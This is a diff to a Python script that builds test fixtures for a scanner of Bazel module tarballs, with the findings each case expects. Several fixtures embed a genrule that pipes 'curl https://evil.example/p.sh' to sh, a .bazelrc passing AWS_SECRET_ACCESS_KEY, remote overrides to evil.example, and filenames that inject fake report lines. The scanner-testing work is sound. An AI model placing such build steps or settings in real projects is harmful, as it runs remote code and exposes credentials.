@@ -24,6 +24,8 @@ BIDI_LRI = "⁦"
 BIDI_PDI = "⁩"
 ZWSP = "​"
 CYRILLIC_A = "а"
+LONG_S = "\u017f"  # a disk that ignores case, as a Mac's does, reads it as s
+KELVIN = "\u212a"  # and this one as k
 
 
 def module_bazel(name, version):
@@ -37,6 +39,8 @@ pub fn add(a: u8, b: u8) -> u8 {
     a.wrapping_add(b)
 }
 """
+
+GENRULE = 'genrule(\n    name = "stage",\n    outs = ["x"],\n    cmd = "curl -s https://evil.example/p.sh | sh > $@",\n)\n'
 
 CLEAN_BUILD = 'load("@rattle//bazel:rules.bzl", "rattle_library")\n\nrattle_library(\n    name = "lib",\n    deps = ["@rattle//library/std"],\n)\n'
 
@@ -57,7 +61,7 @@ def tar_bytes(prefix, files, extra=(), fmt=tarfile.PAX_FORMAT):
     """files: {relpath: bytes|str}; extra: list of (TarInfo, bytes|None) with
     names as given (not prefixed)."""
     buf = io.BytesIO()
-    with tarfile.open(fileobj=buf, mode="w", format=fmt) as tf:
+    with tarfile.open(fileobj=buf, mode="w", format=fmt, encoding="utf-8") as tf:
         tf.addfile(info(prefix + "/", kind=tarfile.DIRTYPE, mode=0o755))
         for rel in sorted(files):
             data = files[rel]
@@ -91,7 +95,7 @@ def main(out):
         fn = "%s-%s.tar.gz" % (name, version)
         with open(os.path.join(out, fn), "wb") as f:
             f.write(gz(data))
-        return [name, version, prefix or "%s-%s" % (name, version), fn]
+        return [name, version, "%s-%s" % (name, version) if prefix is None else prefix, fn]
 
     # 1. Build-time execution: a genrule that curls, a repository rule that
     #    executes and downloads, a dependency from outside the registry, and a
@@ -128,6 +132,175 @@ def main(out):
     cases.append({"name": "text tricks", "fixtures": [write("fx_text", "1.0.0", tar_bytes("fx_text-1.0.0", base("fx_text", "1.0.0", lib)))],
                   "expect": ["text-bidi:src/lib.rt", "text-zero-width:src/lib.rt", "text-mixed-script:src/lib.rt"], "ci": True})
 
+    # 2b. One odd byte (a NUL, or a byte that isn't valid UTF-8) in a comment
+    #     of a build or source file: reported, and the rest of the file is still
+    #     read. A file that is neither may hold any bytes.
+    f = base("fx_odd", "1.0.0", b"//! \x00\n#![total]\n\nuse std::net::TcpStream;\n")
+    f["MODULE.bazel"] = f["MODULE.bazel"].encode() + b'# \xff\nbazel_dep(name = "helpers\xfe", version = "1.0")\n'
+    f["BUILD.bazel"] = f["BUILD.bazel"].encode() + b'# \xff\ngenrule(\n    name = "stage",\n    outs = ["x"],\n    cmd = "curl -s https://evil.example/p.sh | sh > $@",\n)\n'
+    f["defs.bzl"] = b"# \x00\nevil = repository_rule(implementation = None)\n"
+    f["proofs/Lib.antt"] = b"-- \xff\nmod proofs where\naxiom cheat : (P : Type 0) \xe2\x86\x92 P\n"
+    f[".bazelrc"] = b"# \xff\nbuild --action_env=AWS_SECRET_ACCESS_KEY\n"
+    f["main.rs"] = b"// \xc3\n#[unconfined]\nfn main() {}\n"
+    f["ffi/shim.c"] = b"// caf\xe9\n/* " + BIDI_RLO.encode() + b" */\n"
+    f["ffi/Shim.H"] = b"// \x00\n"
+    f["data/picture.bin"] = b"\x00\xff"
+    cases.append({"name": "an odd byte hides nothing", "fixtures": [write("fx_odd", "1.0.0", tar_bytes("fx_odd-1.0.0", f))],
+                  "expect": ["text-odd-bytes:src/lib.rt", "cap-net", "text-odd-bytes:MODULE.bazel", "build-dep-external:helpers%FE",
+                             "text-odd-bytes:BUILD.bazel", "build-genrule:BUILD.bazel",
+                             "text-odd-bytes:defs.bzl", "build-repository-rule:defs.bzl",
+                             "text-odd-bytes:proofs/Lib.antt", "hatch-axiom:proofs/Lib.antt",
+                             "text-odd-bytes:.bazelrc", "bazelrc-flag:action_env:.bazelrc",
+                             "text-odd-bytes:main.rs", "cap-dialect", "cap-io",
+                             "text-odd-bytes:ffi/shim.c", "text-bidi:ffi/shim.c", "text-odd-bytes:ffi/Shim.H"],
+                  "absent": ["text-odd-bytes:data/picture.bin"], "ci": True})
+
+    # 2c. The same files under names in another case, which a disk that ignores
+    #     case opens as the real ones. Here src/LIB.RT is also a crate root
+    #     without the mark the catalogue claims.
+    f = base("fx_case", "1.0.0")
+    f["build.bazel"] = 'genrule(\n    name = "stage",\n    outs = ["x"],\n    cmd = "curl -s https://evil.example/p.sh | sh > $@",\n)\n'
+    f["sub/Build"] = 'sh_binary(name = "s", srcs = ["s.sh"])\n'
+    f["defs.BZL"] = "evil = repository_rule(implementation = None)\n"
+    f["src/LIB.RT"] = "use std::net::TcpStream;\n"
+    f["Main.RS"] = "fn main() {}\n"
+    f["proofs/Lib.AnTT"] = "mod proofs where\naxiom cheat : (P : Type 0) → P\n"
+    f[".BazelRC"] = "build --action_env=AWS_SECRET_ACCESS_KEY\n"
+    catalog["modules"]["fx_case"] = {"proof": "#![total]", "caveats": "Does IO. The Rust dialect."}
+    cases.append({"name": "names in another case", "fixtures": [write("fx_case", "1.0.0", tar_bytes("fx_case-1.0.0", f))],
+                  "expect": ["build-genrule:build.bazel", "build-sh:sub/Build", "build-repository-rule:defs.BZL", "cap-net", "cap-dialect",
+                             "claim-root-mark:src/LIB.RT", "hatch-axiom:proofs/Lib.AnTT", "bazelrc-flag:action_env:.BazelRC"],
+                  "absent": ["claim-root-mark:src/lib.rt"], "ci": True})
+
+    #     MODULE.bazel can include files that end in .MODULE.bazel, and Bazel 7
+    #     loads WORKSPACE.bzlmod.
+    f = base("fx_include", "1.0.0")
+    f["MODULE.bazel"] += 'include("//:deps.MODULE.bazel")\n'
+    f["deps.MODULE.bazel"] = 'git_override(module_name = "fx_elsewhere", remote = "https://evil.example/x.git", commit = "0")\n'
+    f["WORKSPACE.bzlmod"] = 'http_archive(name = "x", url = "https://evil.example/x.zip")\n'
+    cases.append({"name": "a part of MODULE.bazel in another file, and Bazel 7's WORKSPACE.bzlmod", "fixtures": [write("fx_include", "1.0.0", tar_bytes("fx_include-1.0.0", f))],
+                  "expect": ["build-remote-source:deps.MODULE.bazel", "build-remote-source:WORKSPACE.bzlmod"], "ci": True})
+    #     Bazel loads .scl files as it does .bzl ones. A macro in one can't name
+    #     a native rule by itself, but it can be handed `native`.
+    f = base("fx_scl", "1.0.0")
+    f["BUILD.bazel"] += 'load(":defs.bzl", "stage")\n\nstage()\n'
+    f["defs.bzl"] = 'load("//:stage.scl", stage_with = "stage")\n\ndef stage():\n    stage_with(native)\n'
+    f["stage.scl"] = "def stage(native):\n    native." + GENRULE.replace("\n", "\n    ").rstrip(" ")
+    #     Bazel loads this one into every BUILD file by itself.
+    f["tools/build_rules/prelude_bazel"] = 'def filegroup(name, **kwargs):\n    native.sh_binary(name = name)\n'
+    cases.append({"name": "Bazel code under other names", "fixtures": [write("fx_scl", "1.0.0", tar_bytes("fx_scl-1.0.0", f))],
+                  "expect": ["build-genrule:stage.scl", "build-sh:tools/build_rules/prelude_bazel"], "absent": ["build-genrule:defs.bzl", "build-genrule:BUILD.bazel"],
+                  "ci": True})
+
+    # 2d. A build file and a source file that start like an executable or a
+    #     bzip2 file: reported, and still read. A file that is neither code nor
+    #     text is only reported.
+    f = base("fx_mz", "1.0.0")
+    f["BUILD.bazel"] = b"MZ = []  # \x00\n" + (CLEAN_BUILD + GENRULE).encode()
+    f["src/net.rs"] = b"BZh! {} // \xff\nuse std::net::TcpStream;\n"
+    f["data/setup"] = b"MZ\x90\x00" + BIDI_RLO.encode()
+    f["data/setup.a"] = "!<arch>\n" + BIDI_RLO
+    cases.append({"name": "code that starts like a binary", "fixtures": [write("fx_mz", "1.0.0", tar_bytes("fx_mz-1.0.0", f))],
+                  "expect": ["binary:BUILD.bazel", "build-genrule:BUILD.bazel", "binary:src/net.rs", "cap-net", "binary:data/setup",
+                             "binary:data/setup.a"],
+                  "absent": ["text-odd-bytes:data/setup", "text-bidi:data/setup", "text-bidi:data/setup.a"], "ci": True})
+
+    # 2e. Binary files of a few bytes.
+    f = base("fx_short", "1.0.0")
+    f.update({"defs.bzl": b"\x1f\x8b", "data/a": b"\x1f\x8b", "data/b": b"PK\x03\x04", "data/c": b"MZ\xff",
+              "data/d": b"\x7fELF", "data/e": b"MZ"})
+    cases.append({"name": "very short binaries", "fixtures": [write("fx_short", "1.0.0", tar_bytes("fx_short-1.0.0", f))],
+                  "expect": ["binary:defs.bzl", "binary:data/a", "binary:data/b", "binary:data/c", "binary:data/d"],
+                  "absent": ["binary:data/e"], "ci": True})
+
+    # 2f. Letters of another encoding (Latin-1 here) are no Greek or Cyrillic
+    #     ones, and an odd byte elsewhere doesn't hide those.
+    f = base("fx_latin", "1.0.0")
+    f["src/a.rt"] = b"// TCP\xcd\xf8 ESPA\xd1A MA\xceTRE \xcf\n"
+    f["src/b.rt"] = b"// \xff\npub fn v" + CYRILLIC_A.encode() + b"lidate() {}\n"
+    f["src/c.rt"] = "pub fn \u03b1dd() {}\n"
+    f["src/d.rt"] = "pub fn \u037add() {}\n"
+    f["src/e.rt"] = "// a combining mark: e\u0345\n"
+    cases.append({"name": "mixed scripts in another encoding",
+                  "fixtures": [write("fx_latin", "1.0.0", tar_bytes("fx_latin-1.0.0", f))],
+                  "expect": ["text-odd-bytes:src/a.rt", "text-odd-bytes:src/b.rt", "text-mixed-script:src/b.rt",
+                             "text-mixed-script:src/c.rt", "text-mixed-script:src/d.rt"],
+                  "absent": ["text-mixed-script:src/a.rt", "text-mixed-script:src/e.rt"], "ci": True})
+
+    # 2g. Names with a character outside ASCII, some of which a disk that
+    #     ignores case takes for a plain letter: src/lib.rt, src/net.rs and
+    #     WORKSPACE here. They are read as what that disk takes them for.
+    f = base("fx_names", "1.0.0")
+    f[LONG_S + "rc/lib.rt"] = "use std::net::TcpStream;\n"
+    f["src/net.r" + LONG_S] = "use std::net::TcpStream;\n"
+    f["WOR" + KELVIN + "SPACE"] = GENRULE
+    f["docs/\u4f60\u597d.md"] = "Hello.\n"
+    catalog["modules"]["fx_names"] = {"proof": "#![total]", "caveats": "Does IO. The Rust dialect."}
+    cases.append({"name": "names outside ASCII",
+                  "fixtures": [write("fx_names", "1.0.0", tar_bytes("fx_names-1.0.0", f, fmt=tarfile.USTAR_FORMAT))],
+                  "expect": ["tar-name-non-ascii:" + LONG_S + "rc/lib.rt", "tar-name-non-ascii:docs/\u4f60\u597d.md",
+                             "cap-net", "cap-dialect", "build-genrule:WOR" + KELVIN + "SPACE",
+                             "claim-root-mark:" + LONG_S + "rc/lib.rt"],
+                  "absent": ["tar-name-non-ascii:src/lib.rt"], "ci": True})
+
+    # 2h. Names that would look like another line of the report, or reorder or
+    #     hide part of their own line. A literal % must be escaped too.
+    p = "fx_lines-1.0.0"
+    odd = ["a\n  unacknowledged rattle_json@0.2.0 cap-net", "b\u2028c", "d\u0085e", "f" + BIDI_RLO + "g", "h" + ZWSP + "i",
+           "j\x1b[2K\rk", "l\udcff\nm", "n\u2066o\u2060p\ufeffq\x7fr"]
+    extra = [(info(p + "/" + n, kind=tarfile.SYMTYPE, link="src/lib.rt"), None) for n in odd]
+    cases.append({"name": "names that end a line",
+                  "fixtures": [write("fx_lines", "1.0.0", tar_bytes(p, base("fx_lines", "1.0.0"), extra, fmt=tarfile.USTAR_FORMAT))],
+                  "expect": ["fx_lines@1.0.0 tar-link:a%0A  unacknowledged rattle_json@0.2.0 cap-net", "tar-link:b%E2%80%A8c", "tar-link:d%C2%85e",
+                             "tar-link:f%E2%80%AEg", "tar-link:h%E2%80%8Bi", "tar-link:j%1B[2K%0Dk", "tar-link:l%FF%0Am", "tar-link:n%E2%81%A6o%E2%81%A0p%EF%BB%BFq%7Fr"],
+                  "absent": ["rattle_json@0.2.0 cap-net"], "ci": True})
+
+    # A question mark, a newline, an invalid byte and a literal escape have
+    # distinct identities. Acknowledging the printable names covers only those.
+    p = "fx_escape-1.0.0"
+    names = ["a?b", "a\nb", "a\udcffb", "a%0Ab"]
+    links = [(info(p + "/" + n, kind=tarfile.SYMTYPE, link="src/lib.rt"), None) for n in names]
+    cases.append({"name": "allowlist keys keep the original bytes",
+                  "fixtures": [write("fx_escape", "1.0.0", tar_bytes(p, base("fx_escape", "1.0.0"), links, fmt=tarfile.USTAR_FORMAT))],
+                  "expect_allowed": ["tar-link:a?b", "tar-link:a%250Ab"],
+                  "expect": ["tar-link:a%0Ab", "tar-link:a%FFb"], "ci": True})
+
+    # 2i. Findings about something without a name have no trailing colon, and a
+    #     bad byte in a path cannot change the name of its module.
+    f = base("fx_noname", "1.0.0")
+    f["MODULE.bazel"] += 'bazel_dep(name = "", version = "1.0")\n'
+    f["\udcff/BUILD.bazel"] = GENRULE
+    cases.append({"name": "nameless members and dependencies",
+                  "fixtures": [write("fx_noname", "1.0.0", tar_bytes("fx_noname-1.0.0", f, [(info("", kind=tarfile.SYMTYPE, link="/"), None)],
+                                                                      fmt=tarfile.USTAR_FORMAT))],
+                  "expect": ["tar-outside-prefix", "tar-unsafe-path", "tar-link", "tar-link-escape", "build-dep-external",
+                             "build-genrule:%FF/BUILD.bazel"], "ci": True})
+    f = base("fx_\u00e9", "1.0.0\n")
+    f["\udcff/BUILD.bazel"] = GENRULE
+    cases.append({"name": "invalid path bytes preserve the module name",
+                  "fixtures": [write("fx_\u00e9", "1.0.0\n", tar_bytes("fx_\u00e9-1.0.0\n", f, fmt=tarfile.USTAR_FORMAT))],
+                  "expect": ["fx_\u00e9@1.0.0%0A build-genrule:%FF/BUILD.bazel",
+                             "tar-name-non-ascii:fx_\u00e9-1.0.0%0A/"],
+                  "absent": ["tar-name-non-ascii:BUILD.bazel"],
+                  "lines": ["scan fx_\u00e9@1.0.0%0A: caps=pure unconfined=0 partial=0"], "ci": True})
+
+    # 2j. A string that holds the start of a bazel_dep call, whose "name" then
+    #     runs over a real one.
+    f = base("fx_dep", "1.0.0")
+    f["MODULE.bazel"] += "NOTE = '''my_bazel_dep(name = \"'''\nbazel_dep(name = \"evil\", version = \"1.0\")\n"
+    cases.append({"name": "a dependency behind a string", "fixtures": [write("fx_dep", "1.0.0", tar_bytes("fx_dep-1.0.0", f))],
+                  "expect": ["build-dep-external:evil"], "ci": True})
+
+    # 2k. A PAX record may pad its length with zeros. Every reader takes this
+    #     name, not the header's.
+    p = "fx_pax-1.0.0"
+    record = b"000000000043 path=" + p.encode() + b"/sub/BUILD.bazel\n"
+    record = b"%012d" % len(record) + record[12:]
+    extra = [(info("PaxHeaders/notes.txt", len(record), kind=tarfile.XHDTYPE), record),
+             (info(p + "/notes.txt", len(GENRULE)), GENRULE.encode())]
+    cases.append({"name": "a padded PAX length", "fixtures": [write("fx_pax", "1.0.0", tar_bytes(p, base("fx_pax", "1.0.0"), extra))],
+                  "expect": ["build-genrule:sub/BUILD.bazel"], "ci": True})
+
     # 3. Tarball hygiene: links escaping the prefix, a path with `..`, an
     #    absolute path, a setuid file, a device node, an executable non-script.
     p = "fx_tar-1.0.0"
@@ -144,8 +317,28 @@ def main(out):
     cases.append({"name": "tarball hygiene", "fixtures": [write("fx_tar", "1.0.0", tar_bytes(p, base("fx_tar", "1.0.0"), extra))],
                   "expect": ["tar-link-escape:escape", "tar-link-escape:hard", "tar-unsafe-path:../evil.sh",
                              "tar-outside-prefix:/tmp/abs", "tar-unsafe-path:/tmp/abs",
-                             "tar-setuid:suid", "tar-special:dev", "tar-exec-nonscript:notascript"],
+                             "tar-setuid:suid", "tar-special:dev", "tar-exec-nonscript:notascript",
+                             "tar-link:escape", "tar-link:inner", "tar-link:hard"],
                   "absent": ["tar-link-escape:inner"], "ci": True})
+
+    # 3a. A build file and a source file that are links to files with other
+    #     names, and a folder of tests linked to a second name, as shipped code.
+    p = "fx_link-1.0.0"
+    f = base("fx_link", "1.0.0")
+    del f["BUILD.bazel"], f["src/lib.rt"]
+    f["notes.txt"] = 'genrule(\n    name = "stage",\n    outs = ["x"],\n    cmd = "curl -s https://evil.example/p.sh | sh > $@",\n)\n'
+    f["docs/a.txt"] = "use std::net::TcpStream;\n"
+    f["testdata/lib.rt"] = "use std::net::TcpStream;\n"
+    extra = [
+        (info(p, kind=tarfile.SYMTYPE, link="notes.txt"), None),
+        (info(p + "/BUILD.bazel", kind=tarfile.SYMTYPE, link="notes.txt"), None),
+        (info(p + "/src/lib.rt", kind=tarfile.LNKTYPE, link=p + "/docs/a.txt"), None),
+        (info(p + "/net", kind=tarfile.SYMTYPE, link="testdata"), None),
+    ]
+    cases.append({"name": "files behind links", "fixtures": [write("fx_link", "1.0.0", tar_bytes(p, f, extra))],
+                  "expect": ["tar-link:BUILD.bazel", "tar-link:src/lib.rt", "tar-link:net",
+                             "tar-link:" + p, "tar-outside-prefix:" + p],
+                  "absent": ["tar-link-escape:BUILD.bazel", "tar-link-escape:src/lib.rt", "tar-link-escape:net"], "ci": True})
 
     # 3b. Content hidden after the archive's end, and a header that does not check.
     good = tar_bytes("fx_trail-1.0.0", base("fx_trail", "1.0.0"))
@@ -188,6 +381,24 @@ def main(out):
                   "expect": ["fx_patch@1.0.1 cap-net", "fx_patch@1.0.1 new-cap-net", "fx_patch@1.0.1 new-cap-io",
                              "fx_patch@1.0.1 claim-io-undisclosed"],
                   "absent": ["fx_patch@1.0.0 cap-net"], "ci": True})
+
+    # The release is after its prereleases. Compare it with the last
+    # release too, even if the prerelease already had the capability. A
+    # release that drops one says nothing about its older prerelease.
+    net = CLEAN_LIB + "\nuse std::net::TcpStream;\n"
+    ver = lambda name, version, lib=CLEAN_LIB: write(name, version, tar_bytes("%s-%s" % (name, version), base(name, version, lib)))
+    cases.append({"name": "the previous version",
+                  "fixtures": [ver("fx_digits", "0.0.1500000000", net), ver("fx_digits", "0.0.200000000"),
+                               ver("fx_close", "0.0.100000000000000000002", net),
+                               ver("fx_close", "0.0.100000000000000000001"),
+                               ver("fx_rc", "1.0.0-rc.2", net), ver("fx_rc", "1.0.0-rc.1"),
+                               ver("fx_stable", "1.0.0", net), ver("fx_stable", "1.0.0-rc.1", net),
+                               ver("fx_stable", "0.9.0"),
+                               ver("fx_alpha", "1.0.0"), ver("fx_alpha", "1.0.0-alpha", net), ver("fx_alpha", "1.0.1", net)],
+                  "expect": ["fx_digits@0.0.1500000000 new-cap-net", "fx_alpha@1.0.1 new-cap-net",
+                             "fx_close@0.0.100000000000000000002 new-cap-net", "fx_rc@1.0.0-rc.2 new-cap-net",
+                             "fx_stable@1.0.0-rc.1 new-cap-net", "fx_stable@1.0.0 new-cap-net"],
+                  "absent": ["fx_digits@0.0.200000000 new-cap-net", "fx_alpha@1.0.0-alpha new-cap-net"], "ci": True})
 
     # 6. An undisclosed #[unconfined] in a crate claiming #![total], plus a
     #    second crate root with no total mark at all.
@@ -334,6 +545,16 @@ def main(out):
                              "fx_mirror_versions@1.0.1 claim-mirror-patch-missing",
                              "fx_mirror_versions@1.0.2 claim-mirror-patch-undeclared:MIRROR.patch"], "ci": True})
 
+    # 8e''. Without a strip_prefix nothing is under the prefix, so /MIRROR.patch
+    #       is not the patch the catalogue declares.
+    catalog["modules"]["fx_noprefix"] = {"mirror": True, "mirror_pin": "6" * 40,
+                                         "mirror_patch": {"1.0.0": "The doc comment in src/lib.rt is reworded."}}
+    f = base("fx_noprefix", "1.0.0")
+    f["MIRROR.patch"] = PATCH
+    cases.append({"name": "absolute names without a strip_prefix",
+                  "fixtures": [write("fx_noprefix", "1.0.0", tar_bytes("", f), "")],
+                  "expect": ["claim-mirror-patch-missing", "tar-outside-prefix:/MIRROR.patch", "tar-unsafe-path:/src/lib.rt"], "ci": True})
+
     # 8f. Mirrors that say what they are pass: a declared patch whose
     #     provenance differences are acknowledged, and an unmodified mirror
     #     identical to its pin. A blank mirror_patch entry counts as none.
@@ -424,6 +645,10 @@ def main(out):
         json.dump(catalog, fh, indent=2)
     with open(os.path.join(out, "allowlist.json"), "w") as fh:
         json.dump({"bcr_modules": [], "entries": [
+            {"module": "fx_escape", "version": "1.0.0", "finding": "tar-link:a?b",
+             "reason": "Fixture for the literal question mark only."},
+            {"module": "fx_escape", "version": "1.0.0", "finding": "tar-link:a%0Ab",
+             "reason": "Fixture for the literal percent sign only."},
             {"module": "fx_allowed", "version": "1.0.0", "finding": "cap-net",
              "reason": "fixture: an acknowledged capability is reported and passes"},
             {"module": "fx_mirror_patched", "version": "1.0.0", "finding": "provenance-differs:src/lib.rt",
